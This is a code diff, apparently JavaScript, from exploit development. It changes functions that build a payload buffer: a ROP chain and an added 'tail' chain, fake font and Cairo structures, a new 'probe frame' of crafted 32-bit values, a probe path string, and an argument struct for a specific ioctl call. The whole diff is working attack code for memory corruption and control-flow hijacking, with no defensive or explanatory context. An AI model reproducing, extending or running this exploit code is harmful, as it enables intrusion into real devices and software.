@@ -65,19 +65,40 @@ function writeFakeCairo(bytes, moduleBase, chunkBase) {
 
 }
 //#endregion
+//#region ProbeFrame
+function writeProbeFrame(bytes, F) {
+  for (let i = 0; i < 72; i += 1) bytes[F + i] = 0;
+  writeU32(bytes, F + 0x30, 0x80000000);
+  writeU32(bytes, F + 0x34, 0x80000000);
+  writeU32(bytes, F + 0x38, 0xc0011000);
+  writeU32(bytes, F + 0x04, 0x80000000);
+  writeU32(bytes, F + 0x08, 0xc0044000);
+  writeU32(bytes, F + 0x0c, 0);
+  writeU32(bytes, F + 0x10, 0x2987);
+  writeU32(bytes, F + 0x14, 0);
+  writeU32(bytes, F + 0x18, 0x0000226e);
+  writeU32(bytes, F + 0x1c, 0);
+}
+//#endregion
 //#region FinalChunk
 function buildFinalChunkBytes(moduleBase, chunkBase, requestAddr) {
   const LAYOUT = activeLayout();
   const bytes = new Uint8Array(LAYOUT.chars);
-  const { q } = buildRopQwords(moduleBase, chunkBase, requestAddr);
+  const { q, tail } = buildRopQwords(moduleBase, chunkBase, requestAddr);
   for (let i = 0; i < q.length; i += 1) writeU64(bytes, LAYOUT.objects.sf + 8 * i, q[i]);
   writeFakeFont(bytes, moduleBase, chunkBase);
   writeFakeCairo(bytes, moduleBase, chunkBase);
-  const off = LAYOUT.inlineRequestOffset;
-  writeU32(bytes, off + REQUEST_MAGIC_OFFSET, REQUEST_MAGIC);
-  writeU32(bytes, off + REQUEST_TAG_OFFSET, REQUEST_TAG);
-  for (let i = 0; i < NOTIFY_TEXT.length; i += 1) bytes[off + REQUEST_TEXT_OFFSET + i] = NOTIFY_TEXT.charCodeAt(i) & 0x7f;
-  bytes[off + REQUEST_TEXT_OFFSET + NOTIFY_TEXT.length] = 0;
+  for (let i = 0; i < tail.length; i += 1) writeU64(bytes, LAYOUT.objects.p2 + 8 * i, tail[i]);
+  const poff = LAYOUT.objects.path;
+  for (let i = 0; i < PROBE_PATH.length; i += 1) bytes[poff + i] = PROBE_PATH.charCodeAt(i) & 0x7f;
+  bytes[poff + PROBE_PATH.length] = 0;
+  writeU64(bytes, LAYOUT.objects.r2, PROBE_EMPTY);
+  // ioctl(0xc0848119) argument struct: {0x10001, 0x1020, 0, 0}
+  const A = LAYOUT.objects.argbuf;
+  writeU32(bytes, A, 0x10001);
+  writeU32(bytes, A + 4, 0x1020);
+  writeU32(bytes, A + 8, 0);
+  writeU32(bytes, A + 12, 0);
   return bytes;
 }
 
